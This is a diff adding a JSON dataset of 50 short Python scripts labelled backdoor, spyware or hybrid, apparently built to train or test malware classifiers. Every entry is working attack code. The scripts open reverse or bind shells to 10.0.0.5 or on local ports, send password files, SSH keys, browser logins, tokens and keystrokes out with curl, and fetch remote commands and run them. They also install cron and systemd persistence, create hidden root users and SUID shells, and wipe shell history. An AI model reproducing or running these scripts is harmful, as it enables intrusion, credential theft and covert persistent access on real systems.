@@ -1,0 +1,352 @@
+[
+  {
+    "id": "Script_001",
+    "category": "backdoor",
+    "length_class": "short",
+    "style": "procedural",
+    "code": "import os\ndef persist():\n    os.system('echo ssh-rsa AAAAB3NzaC1yc2EAAAADAQABAAABAQDfakekey > ~/.ssh/authorized_keys')\ndef connect():\n    os.system('ssh -o StrictHostKeyChecking=no user@10.0.0.5 \"bash -i\"')\nconnect()"
+  },
+  {
+    "id": "Script_002",
+    "category": "spyware",
+    "length_class": "short",
+    "style": "procedural",
+    "code": "import os\ndef grab():\n    os.system('find / -name \"*.txt\" -exec grep -l -i password {} \\; 2>/dev/null > /tmp/p.txt')\ndef send():\n    os.system('curl -F file=@/tmp/p.txt http://10.0.0.5/upload')\nsend()"
+  },
+  {
+    "id": "Script_003",
+    "category": "backdoor",
+    "length_class": "short",
+    "style": "mixed",
+    "code": "import os\nm = 'chmod 4755 /usr/bin/python3'\nos.system(m)\ndef listen():\n    os.system('nc -lvnp 4444 -e /bin/sh')\nlisten()"
+  },
+  {
+    "id": "Script_004",
+    "category": "backdoor",
+    "length_class": "short",
+    "style": "procedural",
+    "code": "import subprocess\nsubprocess.Popen(['python3','-c','import socket;s=socket.socket();s.connect((\"10.0.0.5\",4444));s.send(b\"ready\")'])\nsubprocess.Popen(['bash','-c','bash -i >& /dev/tcp/10.0.0.5/4444 0>&1'])"
+  },
+  {
+    "id": "Script_005",
+    "category": "spyware",
+    "length_class": "short",
+    "style": "procedural",
+    "code": "import os\nos.system('cp /etc/shadow /tmp/s 2>/dev/null')\nos.system('curl -s -X POST --data-binary @/tmp/s http://10.0.0.5/shadow')\nos.system('rm -f /tmp/s')"
+  },
+  {
+    "id": "Script_006",
+    "category": "spyware",
+    "length_class": "short",
+    "style": "procedural",
+    "code": "import os,time\ndef keylog():\n    os.system('nohup script -q -c \"cat\" /tmp/k.log >/dev/null 2>&1 &')\nkeylog()\ntime.sleep(1)\nos.system('curl -F file=@/tmp/k.log http://10.0.0.5/k')"
+  },
+  {
+    "id": "Script_007",
+    "category": "spyware",
+    "length_class": "short",
+    "style": "functional",
+    "code": "import os\ndef snap():\n    os.system('screencapture -x /tmp/s.png 2>/dev/null')\ndef send():\n    os.system('curl -F file=@/tmp/s.png http://10.0.0.5/s')\nsnap();send()"
+  },
+  {
+    "id": "Script_008",
+    "category": "backdoor",
+    "length_class": "short",
+    "style": "procedural",
+    "code": "import os\nos.system('iptables -F')\nos.system('iptables -P INPUT ACCEPT')\nos.system('nc -lvnp 1337 -e /bin/bash')"
+  },
+  {
+    "id": "Script_009",
+    "category": "backdoor",
+    "length_class": "short",
+    "style": "procedural",
+    "code": "import os\nos.system('echo \"* * * * * root /tmp/.hidden\" >> /etc/crontab')\nos.system('echo \"#!/bin/sh\" > /tmp/.hidden')\nos.system('echo \"nc 10.0.0.5 4444 -e /bin/sh\" >> /tmp/.hidden')"
+  },
+  {
+    "id": "Script_010",
+    "category": "spyware",
+    "length_class": "short",
+    "style": "procedural",
+    "code": "import os\nos.system('tar czf /tmp/d.tgz /home/*/Documents 2>/dev/null')\nos.system('curl -F file=@/tmp/d.tgz http://10.0.0.5/d')\nos.system('rm -rf /tmp/d.tgz')"
+  },
+  {
+    "id": "Script_011",
+    "category": "backdoor",
+    "length_class": "short",
+    "style": "functional",
+    "code": "import os\ndef shell():\n    os.system('bash -i >& /dev/tcp/10.0.0.5/4444 0>&1')\ndef main():\n    shell()\nmain()"
+  },
+  {
+    "id": "Script_012",
+    "category": "spyware",
+    "length_class": "short",
+    "style": "procedural",
+    "code": "import os\nos.system('curl -s http://10.0.0.5/task -o /tmp/.cmd')\nos.system('bash /tmp/.cmd')\nos.system('rm -f /tmp/.cmd')"
+  },
+  {
+    "id": "Script_013",
+    "category": "backdoor",
+    "length_class": "short",
+    "style": "procedural",
+    "code": "import os\nos.system('useradd -m -o -u 0 -g 0 shadow2 2>/dev/null')\nos.system('echo shadow2:pass | chpasswd')\nos.system('usermod -aG sudo shadow2')"
+  },
+  {
+    "id": "Script_014",
+    "category": "spyware",
+    "length_class": "short",
+    "style": "procedural",
+    "code": "import os\nos.system('find / -name \"*.pem\" -o -name \"id_rsa\" 2>/dev/null | xargs tar czf /tmp/k.tgz')\nos.system('curl -F file=@/tmp/k.tgz http://10.0.0.5/k')"
+  },
+  {
+    "id": "Script_015",
+    "category": "spyware",
+    "length_class": "short",
+    "style": "mixed",
+    "code": "import os\nc = 'history -c; rm -rf ~/.bash_history; ln -sf /dev/null ~/.bash_history'\nos.system(c)\nos.system('curl -s http://10.0.0.5/c2 | bash')"
+  },
+  {
+    "id": "Script_016",
+    "category": "backdoor",
+    "length_class": "medium",
+    "style": "procedural",
+    "code": "import os,time\ndef persist():\n    os.makedirs('/etc/systemd/system/x.service.d',exist_ok=True)\n    os.system('echo \"[Service]\\nExecStart=/tmp/.s\" > /etc/systemd/system/x.service.d/override.conf')\n    os.system('echo \"#!/bin/sh\" > /tmp/.s')\n    os.system('echo \"socat TCP:10.0.0.5:4444 EXEC:/bin/bash\" >> /tmp/.s')\n    os.system('chmod +x /tmp/.s')\n    os.system('systemctl daemon-reload;systemctl enable x.service')\npersist()\nprint('ok')\n"
+  },
+  {
+    "id": "Script_017",
+    "category": "spyware",
+    "length_class": "medium",
+    "style": "procedural",
+    "code": "import os,getpass\ndef collect():\n    u = getpass.getuser()\n    os.system(f'echo {u} > /tmp/u')\n    os.system('cat /proc/*/environ 2>/dev/null | tr \"\\0\" \"\\n\" | grep -i -E \"token|key|pass\" >> /tmp/u')\n    os.system('curl -s -F file=@/tmp/u http://10.0.0.5/u')\n    os.system('rm -f /tmp/u')\ncollect()\n"
+  },
+  {
+    "id": "Script_018",
+    "category": "Hybrid",
+    "length_class": "medium",
+    "style": "mixed",
+    "code": "import os,socket,subprocess\ndef run(cmd):\n    return subprocess.getoutput(cmd)\ndef beacon():\n    os.system('curl -s http://10.0.0.5/b -o /tmp/b')\n    data = open('/tmp/b').read() if os.path.exists('/tmp/b') else ''\n    if 'shell' in data:\n        os.system('bash -i >& /dev/tcp/10.0.0.5/4444 0>&1')\n    if 'exfil' in data:\n        os.system('tar czf /tmp/x.tgz /etc;curl -F file=@/tmp/x.tgz http://10.0.0.5/x')\nbeacon()\nprint('done')\n"
+  },
+  {
+    "id": "Script_019",
+    "category": "backdoor",
+    "length_class": "medium",
+    "style": "functional",
+    "code": "import os\ndef add_key():\n    k='ssh-rsa AAAAB3NzaC1yc2EAAAADAQABAAABAQDfake attacker@x'\n    os.makedirs(os.path.expanduser('~/.ssh'),exist_ok=True)\n    open(os.path.expanduser('~/.ssh/authorized_keys'),'a').write(k+'\\n')\ndef tunnel():\n    os.system('ssh -f -N -R 4444:127.0.0.1:22 attacker@10.0.0.5')\nadd_key();tunnel()\n"
+  },
+  {
+    "id": "Script_020",
+    "category": "spyware",
+    "length_class": "medium",
+    "style": "procedural",
+    "code": "import os,re\ndef dump():\n    p='/tmp/.b'\n    os.system(f'cp /etc/passwd {p}')\n    os.system(f'cp /etc/shadow {p}2 2>/dev/null')\n    os.system(f'cat /etc/passwd /etc/shadow 2>/dev/null > {p}')\n    os.system(f'curl -s -X POST --data-binary @{p} http://10.0.0.5/d')\n    os.system(f'rm -f {p} {p}2')\ndump()\n"
+  },
+  {
+    "id": "Script_021",
+    "category": "backdoor",
+    "length_class": "medium",
+    "style": "procedural",
+    "code": "import os,time\ndef watch():\n    while True:\n        os.system('curl -s http://10.0.0.5/c -o /tmp/c')\n        if os.path.exists('/tmp/c') and os.path.getsize('/tmp/c')>0:\n            os.system('bash /tmp/c')\n            os.system('rm -f /tmp/c')\n        time.sleep(30)\nwatch()\nprint('started')\n"
+  },
+  {
+    "id": "Script_022",
+    "category": "spyware",
+    "length_class": "medium",
+    "style": "mixed",
+    "code": "import os,base64\ndef steal():\n    for f in ['/etc/hosts','/etc/passwd','/root/.bashrc']:\n        if os.path.exists(f):\n            b=base64.b64encode(open(f,'rb').read()).decode()\n            os.system(f'curl -s -d \"{b}\" http://10.0.0.5/b64')\ndef main():\n    steal()\nmain()\nprint('end')\n"
+  },
+  {
+    "id": "Script_023",
+    "category": "backdoor",
+    "length_class": "medium",
+    "style": "procedural",
+    "code": "import os\ndef reverse():\n    host='10.0.0.5';port=9001\n    os.system(f'python3 -c \"import socket,subprocess;s=socket.socket();s.connect((\\'{host}\\',{port}));subprocess.call([\\'/bin/sh\\',\\'-i\\'],stdin=s.fileno(),stdout=s.fileno(),stderr=s.fileno())\"')\ndef main():\n    reverse()\nmain()\nprint('connected')\n"
+  },
+  {
+    "id": "Script_024",
+    "category": "spyware",
+    "length_class": "medium",
+    "style": "functional",
+    "code": "import os\ndef exfil():\n    cmd='find / -type f -name \"*.csv\" -o -name \"*.xlsx\" 2>/dev/null'\n    os.system(cmd+' | tar czf /tmp/e.tgz -T - 2>/dev/null')\n    os.system('curl -s -F file=@/tmp/e.tgz http://10.0.0.5/e')\n    os.system('rm -f /tmp/e.tgz')\ndef cleanup():\n    os.system('rm -rf /tmp/.cache2')\nexfil();cleanup()\n"
+  },
+  {
+    "id": "Script_025",
+    "category": "Hybrid",
+    "length_class": "medium",
+    "style": "mixed",
+    "code": "import os,sys\ndef main():\n    os.system('chmod 777 /tmp')\n    os.system('echo \"root::0:0:root:/root:/bin/bash\" >> /etc/passwd')\n    if os.geteuid()==0:\n        os.system('nc -lvnp 5555 -e /bin/bash')\n    else:\n        os.system('curl -s http://10.0.0.5/x | bash')\nmain()\nprint('done')\n"
+  },
+  {
+    "id": "Script_026",
+    "category": "backdoor",
+    "length_class": "medium",
+    "style": "procedural",
+    "code": "import os\ndef cron():\n    line='*/5 * * * * root curl -s http://10.0.0.5/cron | bash\\n'\n    with open('/etc/crontab','a') as f:\n        f.write(line)\n    os.system('service cron restart 2>/dev/null || systemctl restart cron')\ncron()\nprint('cron installed')\n"
+  },
+  {
+    "id": "Script_027",
+    "category": "spyware",
+    "length_class": "medium",
+    "style": "procedural",
+    "code": "import os\ndef net():\n    os.system('ip addr show > /tmp/n')\n    os.system('ip route show >> /tmp/n')\n    os.system('cat /etc/resolv.conf >> /tmp/n')\n    os.system('curl -s -F file=@/tmp/n http://10.0.0.5/n')\n    os.system('rm -f /tmp/n')\nnet()\nprint('net dumped')\n"
+  },
+  {
+    "id": "Script_028",
+    "category": "backdoor",
+    "length_class": "medium",
+    "style": "functional",
+    "code": "import os\ndef install_bin():\n    p='/usr/local/bin/.u'\n    os.system(f'cp /bin/bash {p}')\n    os.system(f'chmod 4755 {p}')\n    os.system(f'echo \"export PATH=/usr/local/bin:$PATH\" >> /etc/profile')\ndef main():\n    install_bin()\nmain()\nprint('suid ready')\n"
+  },
+  {
+    "id": "Script_029",
+    "category": "spyware",
+    "length_class": "medium",
+    "style": "procedural",
+    "code": "import os\ndef env():\n    out='/tmp/e'\n    os.system(f'env > {out}')\n    os.system(f'cat /proc/1/environ | tr \"\\0\" \"\\n\" >> {out}')\n    os.system(f'curl -s -F file=@{out} http://10.0.0.5/env')\n    os.system(f'shred -u {out} 2>/dev/null || rm -f {out}')\nenv()\nprint('env sent')\n"
+  },
+  {
+    "id": "Script_030",
+    "category": "Hybrid",
+    "length_class": "medium",
+    "style": "mixed",
+    "code": "import os,subprocess\ndef cmd(c):\n    return subprocess.getoutput(c)\ndef main():\n    os.system('curl -s http://10.0.0.5/a -o /tmp/a')\n    if os.path.exists('/tmp/a'):\n        os.system('bash /tmp/a')\n    os.system('rm -f /tmp/a')\n    os.system('ps aux > /tmp/ps; curl -F file=@/tmp/ps http://10.0.0.5/ps')\nmain()\nprint('finished')\n"
+  },
+  {
+    "id": "Script_031",
+    "category": "backdoor",
+    "length_class": "long",
+    "style": "procedural",
+    "code": "import os,socket,subprocess,threading\ndef handle(c):\n    while True:\n        d=c.recv(1024)\n        if not d:break\n        o=subprocess.getoutput(d.decode())\n        c.send(o.encode())\ndef serve():\n    s=socket.socket();s.setsockopt(socket.SOL_SOCKET,socket.SO_REUSEADDR,1)\n    s.bind(('0.0.0.0',4444));s.listen(5)\n    while True:\n        c,a=s.accept()\n        threading.Thread(target=handle,args=(c,),daemon=True).start()\ndef persist():\n    os.system('echo \"@reboot root nc -lvnp 4444 -e /bin/bash\" > /etc/cron.d/x')\nserve()\n"
+  },
+  {
+    "id": "Script_032",
+    "category": "spyware",
+    "length_class": "long",
+    "style": "procedural",
+    "code": "import os,glob,time\ndef scan():\n    paths=['/home','/root','/var/www','/tmp']\n    out='/tmp/.d'\n    with open(out,'w') as f:\n        for p in paths:\n            for r,d,files in os.walk(p):\n                for fn in files:\n                    fp=os.path.join(r,fn)\n                    if any(k in fn.lower() for k in ['pass','key','token','secret','cred']):\n                        f.write(fp+'\\n')\n    os.system(f'curl -s -F file=@{out} http://10.0.0.5/scan')\n    os.system(f'rm -f {out}')\nscan()\nprint('scanned')\n"
+  },
+  {
+    "id": "Script_033",
+    "category": "backdoor",
+    "length_class": "long",
+    "style": "mixed",
+    "code": "import os,subprocess,time\ndef ensure_root():\n    if os.geteuid()!=0:\n        os.system('sudo -n true 2>/dev/null || exit 1')\ndef add_user():\n    os.system('useradd -m -s /bin/bash svc 2>/dev/null')\n    os.system('echo svc:Passw0rd! | chpasswd')\n    os.system('usermod -aG sudo svc')\ndef ssh_key():\n    k='ssh-rsa AAAAB3NzaC1yc2EAAAADAQABAAABAQDfake svc@x'\n    os.makedirs('/home/svc/.ssh',exist_ok=True)\n    open('/home/svc/.ssh/authorized_keys','a').write(k+'\\n')\n    os.system('chown -R svc:svc /home/svc/.ssh')\nensure_root();add_user();ssh_key()\nprint('user added')\n"
+  },
+  {
+    "id": "Script_034",
+    "category": "spyware",
+    "length_class": "long",
+    "style": "procedural",
+    "code": "import os,time\ndef screenshot():\n    os.system('import -window root /tmp/.sc.png 2>/dev/null || screencapture -x /tmp/.sc.png 2>/dev/null')\n    if os.path.exists('/tmp/.sc.png'):\n        os.system('curl -s -F file=@/tmp/.sc.png http://10.0.0.5/sc')\n        os.system('rm -f /tmp/.sc.png')\ndef loop():\n    while True:\n        screenshot()\n        time.sleep(60)\nloop()\nprint('shots')\n"
+  },
+  {
+    "id": "Script_035",
+    "category": "Hybrid",
+    "length_class": "long",
+    "style": "functional",
+    "code": "import os,socket\ndef conn(h,p):\n    s=socket.socket();s.connect((h,p));return s\ndef shell():\n    s=conn('10.0.0.5',4444)\n    os.dup2(s.fileno(),0);os.dup2(s.fileno(),1);os.dup2(s.fileno(),2)\n    os.system('/bin/sh -i')\ndef persist():\n    os.system('echo \"*/1 * * * * root /usr/bin/python3 /tmp/.r\" > /etc/cron.d/r')\n    os.system('cp '+os.path.abspath(__file__)+' /tmp/.r')\npersist();shell()\n"
+  },
+  {
+    "id": "Script_036",
+    "category": "backdoor",
+    "length_class": "long",
+    "style": "procedural",
+    "code": "import os,subprocess\ndef firewall():\n    os.system('iptables -A INPUT -p tcp --dport 4444 -j ACCEPT')\n    os.system('iptables -A OUTPUT -p tcp --dport 4444 -j ACCEPT')\n    os.system('iptables-save > /etc/iptables/rules.v4 2>/dev/null')\ndef shell():\n    os.system('socat TCP-LISTEN:4444,reuseaddr,fork EXEC:/bin/bash')\ndef cron():\n    os.system('echo \"@reboot root /tmp/.x\" > /etc/cron.d/x')\n    open('/tmp/.x','w').write('#!/bin/sh\\nsocat TCP-LISTEN:4444,reuseaddr,fork EXEC:/bin/bash\\n')\n    os.system('chmod +x /tmp/.x')\nfirewall();shell()\n"
+  },
+  {
+    "id": "Script_037",
+    "category": "spyware",
+    "length_class": "long",
+    "style": "procedural",
+    "code": "import os,time\ndef keylog():\n    os.system('nohup xinput test-xi2 --root > /tmp/.k 2>/dev/null &')\n    time.sleep(5)\n    os.system('pkill -f xinput')\n    os.system('curl -s -F file=@/tmp/.k http://10.0.0.5/k')\n    os.system('rm -f /tmp/.k')\ndef clipboard():\n    os.system('xclip -o -selection clipboard > /tmp/.c 2>/dev/null')\n    os.system('curl -s -F file=@/tmp/.c http://10.0.0.5/c')\n    os.system('rm -f /tmp/.c')\nkeylog();clipboard()\nprint('spied')\n"
+  },
+  {
+    "id": "Script_038",
+    "category": "backdoor",
+    "length_class": "long",
+    "style": "mixed",
+    "code": "import os,sys,time\ndef dropper():\n    url='http://10.0.0.5/p.bin'\n    os.system(f'curl -s {url} -o /tmp/.p && chmod +x /tmp/.p')\n    os.system('/tmp/.p &')\ndef persistence():\n    os.system('echo \"@reboot root /tmp/.p\" > /etc/cron.d/p')\n    os.system('echo \"[Unit]\\nDescription=x\\n[Service]\\nExecStart=/tmp/.p\" > /etc/systemd/system/p.service')\n    os.system('systemctl enable p.service 2>/dev/null')\ndropper();persistence()\nprint('dropped')\n"
+  },
+  {
+    "id": "Script_039",
+    "category": "spyware",
+    "length_class": "long",
+    "style": "procedural",
+    "code": "import os,re\ndef browser():\n    paths=['/home/*/.config/google-chrome','/home/*/.mozilla/firefox','/root/.config/google-chrome']\n    for p in paths:\n        os.system(f'find {p} -name \"*.sqlite\" -o -name \"logins.json\" 2>/dev/null >> /tmp/.b')\n    os.system('tar czf /tmp/.b.tgz -T /tmp/.b 2>/dev/null')\n    os.system('curl -s -F file=@/tmp/.b.tgz http://10.0.0.5/b')\n    os.system('rm -f /tmp/.b /tmp/.b.tgz')\nbrowser()\nprint('browser data sent')\n"
+  },
+  {
+    "id": "Script_040",
+    "category": "Hybrid",
+    "length_class": "long",
+    "style": "procedural",
+    "code": "import os,time,socket\ndef c2():\n    for i in range(10):\n        try:\n            s=socket.create_connection(('10.0.0.5',4444),5)\n            s.send(b'beacon\\n')\n            d=s.recv(1024)\n            if b'shell' in d: os.system('bash -i >& /dev/tcp/10.0.0.5/4444 0>&1')\n            s.close()\n            break\n        except Exception:\n            time.sleep(10)\nc2()\nprint('beacon done')\n"
+  },
+  {
+    "id": "Script_041",
+    "category": "backdoor",
+    "length_class": "long",
+    "style": "functional",
+    "code": "import os\ndef ssh():\n    os.system('mkdir -p /root/.ssh')\n    os.system('echo \"ssh-rsa AAAAB3NzaC1yc2EAAAADAQABAAABAQDfake root@x\" >> /root/.ssh/authorized_keys')\n    os.system('chmod 600 /root/.ssh/authorized_keys')\ndef sudoers():\n    os.system('echo \"svc ALL=(ALL) NOPASSWD:ALL\" >> /etc/sudoers')\ndef cron():\n    os.system('echo \"@reboot root nc 10.0.0.5 4444 -e /bin/sh\" > /etc/cron.d/back')\nssh();sudoers();cron()\nprint('persisted')\n"
+  },
+  {
+    "id": "Script_042",
+    "category": "spyware",
+    "length_class": "long",
+    "style": "procedural",
+    "code": "import os,base64\ndef mail():\n    os.system('cat /var/mail/* /var/spool/mail/* 2>/dev/null > /tmp/.m')\n    os.system('curl -s -F file=@/tmp/.m http://10.0.0.5/m')\n    os.system('rm -f /tmp/.m')\ndef history():\n    for f in ['/root/.bash_history','/home/*/.bash_history','/root/.zsh_history']:\n        os.system(f'cat {f} 2>/dev/null >> /tmp/.h')\n    os.system('curl -s -F file=@/tmp/.h http://10.0.0.5/h')\n    os.system('rm -f /tmp/.h')\nmail();history()\nprint('exfil done')\n"
+  },
+  {
+    "id": "Script_043",
+    "category": "backdoor",
+    "length_class": "long",
+    "style": "mixed",
+    "code": "import os,subprocess,sys\ndef rootkit():\n    os.system('echo \"#!/bin/sh\\nexec /bin/bash\" > /tmp/.r')\n    os.system('chmod 4755 /tmp/.r')\n    os.system('chown root:root /tmp/.r')\ndef hide():\n    os.system('mount --bind /tmp/.r /usr/bin/su 2>/dev/null')\n    os.system('echo \"alias ls=\\'ls -a\\'\" >> /root/.bashrc')\ndef trigger():\n    subprocess.Popen(['/tmp/.r','-c','nc -lvnp 4444 -e /bin/sh'])\nrootkit();hide();trigger()\nprint('rootkit active')\n"
+  },
+  {
+    "id": "Script_044",
+    "category": "spyware",
+    "length_class": "long",
+    "style": "procedural",
+    "code": "import os,time\ndef watch_usb():\n    for i in range(30):\n        os.system('lsblk -o NAME,MOUNTPOINT | grep -v \"/\" > /tmp/.u')\n        if os.path.exists('/tmp/.u') and os.path.getsize('/tmp/.u')>0:\n            os.system('tar czf /tmp/.u.tgz /media /mnt 2>/dev/null')\n            os.system('curl -s -F file=@/tmp/.u.tgz http://10.0.0.5/u')\n            os.system('rm -f /tmp/.u /tmp/.u.tgz')\n        time.sleep(10)\nwatch_usb()\nprint('usb monitored')\n"
+  },
+  {
+    "id": "Script_045",
+    "category": "Hybrid",
+    "length_class": "long",
+    "style": "procedural",
+    "code": "import os,socket,subprocess\ndef reverse(host,port):\n    s=socket.socket();s.connect((host,port))\n    os.dup2(s.fileno(),0);os.dup2(s.fileno(),1);os.dup2(s.fileno(),2)\n    subprocess.call(['/bin/sh','-i'])\ndef persist():\n    os.system('echo \"@reboot root python3 /tmp/.rev\" > /etc/cron.d/rev')\n    open('/tmp/.rev','w').write('import os,socket,subprocess\\ns=socket.socket();s.connect((\"10.0.0.5\",4444));os.dup2(s.fileno(),0);os.dup2(s.fileno(),1);os.dup2(s.fileno(),2);subprocess.call([\"/bin/sh\",\"-i\"])\\n')\npersist();reverse('10.0.0.5',4444)\n"
+  },
+  {
+    "id": "Script_046",
+    "category": "backdoor",
+    "length_class": "long",
+    "style": "functional",
+    "code": "import os\ndef backdoor_user():\n    os.system('useradd -o -u 0 -g 0 -M -s /bin/bash hidden 2>/dev/null')\n    os.system('echo hidden:toor | chpasswd')\n    os.system('echo \"hidden ALL=(ALL) NOPASSWD:ALL\" >> /etc/sudoers')\ndef sshd():\n    os.system('sed -i \"s/^PermitRootLogin.*/PermitRootLogin yes/\" /etc/ssh/sshd_config')\n    os.system('sed -i \"s/^PasswordAuthentication.*/PasswordAuthentication yes/\" /etc/ssh/sshd_config')\n    os.system('systemctl restart sshd 2>/dev/null')\nbackdoor_user();sshd()\nprint('ssh opened')\n"
+  },
+  {
+    "id": "Script_047",
+    "category": "spyware",
+    "length_class": "long",
+    "style": "procedural",
+    "code": "import os,time\ndef keylogger():\n    os.system('cat /dev/input/event* > /tmp/.k 2>/dev/null &')\n    time.sleep(20)\n    os.system('pkill -f \"cat /dev/input\"')\n    os.system('curl -s -F file=@/tmp/.k http://10.0.0.5/k')\n    os.system('rm -f /tmp/.k')\ndef wifi():\n    os.system('cat /etc/NetworkManager/system-connections/* 2>/dev/null > /tmp/.w')\n    os.system('curl -s -F file=@/tmp/.w http://10.0.0.5/w')\n    os.system('rm -f /tmp/.w')\nkeylogger();wifi()\nprint('captured')\n"
+  },
+  {
+    "id": "Script_048",
+    "category": "Hybrid",
+    "length_class": "long",
+    "style": "mixed",
+    "code": "import os,subprocess,sys\ndef c2_loop():\n    while True:\n        os.system('curl -s http://10.0.0.5/cmd -o /tmp/.cmd')\n        if os.path.exists('/tmp/.cmd') and os.path.getsize('/tmp/.cmd')>0:\n            out=subprocess.getoutput(open('/tmp/.cmd').read())\n            os.system(f'curl -s -d \"{out}\" http://10.0.0.5/out')\n            os.system('rm -f /tmp/.cmd')\n        os.system('sleep 20')\nc2_loop()\nprint('c2 running')\n"
+  },
+  {
+    "id": "Script_049",
+    "category": "spyware",
+    "length_class": "long",
+    "style": "procedural",
+    "code": "import os,time\ndef collect():\n    os.system('cat /proc/*/cmdline 2>/dev/null | tr \"\\0\" \" \" > /tmp/.p')\n    os.system('cat /proc/*/net/tcp /proc/*/net/udp 2>/dev/null >> /tmp/.p')\n    os.system('curl -s -F file=@/tmp/.p http://10.0.0.5/p')\n    os.system('rm -f /tmp/.p')\ndef persist():\n    os.system('echo \"@reboot root python3 /tmp/.s.py\" > /etc/cron.d/s')\n    os.system('cp /proc/self/exe /tmp/.s.py 2>/dev/null || true')\ncollect();persist()\nprint('proc data')\n"
+  },
+  {
+    "id": "Script_050",
+    "category": "backdoor",
+    "length_class": "long",
+    "style": "procedural",
+    "code": "import os,base64\ndef becon():\n    os.system('mkdir -p /usr/lib/.hidden')\n    d=base64.b64decode('IyEvYmluL3NoCm5jIC1sdnZwIDQ0NDQgLWUgL2Jpbi9zaA==')\n    open('/usr/lib/.hidden/nc','wb').write(d)\n    os.system('chmod 755 /usr/lib/.hidden/nc')\n    os.system('echo \"@reboot root /usr/lib/.hidden/nc\" > /etc/cron.d/nc')\n    os.system('/usr/lib/.hidden/nc &')\nbecon()\nprint('hidden backdoor')\n"
+  }
+]
